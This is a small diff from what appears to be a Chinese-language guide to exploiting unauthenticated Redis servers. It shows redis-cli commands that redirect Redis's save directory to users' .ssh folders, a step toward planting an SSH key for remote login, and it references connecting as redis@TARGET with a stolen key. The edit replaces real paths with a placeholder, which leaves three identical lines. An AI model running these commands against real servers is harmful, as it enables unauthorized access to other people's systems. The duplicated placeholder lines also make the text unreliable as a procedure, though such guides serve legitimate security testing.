@@ -276,9 +276,9 @@ ssh -i /tmp/redis_rsa redis@TARGET
 ```bash
 # 测试不同用户的 home 目录是否可写
 redis-cli -h TARGET -p 6379 CONFIG SET dir /root/.ssh
-redis-cli -h TARGET -p 6379 CONFIG SET dir /home/www/.ssh
-redis-cli -h TARGET -p 6379 CONFIG SET dir /home/ubuntu/.ssh
-redis-cli -h TARGET -p 6379 CONFIG SET dir /home/admin/.ssh
+redis-cli -h TARGET -p 6379 CONFIG SET dir <WORKDIR>/.ssh
+redis-cli -h TARGET -p 6379 CONFIG SET dir <WORKDIR>/.ssh
+redis-cli -h TARGET -p 6379 CONFIG SET dir <WORKDIR>/.ssh
 # 返回 OK 说明目录存在且可写
 ```
 
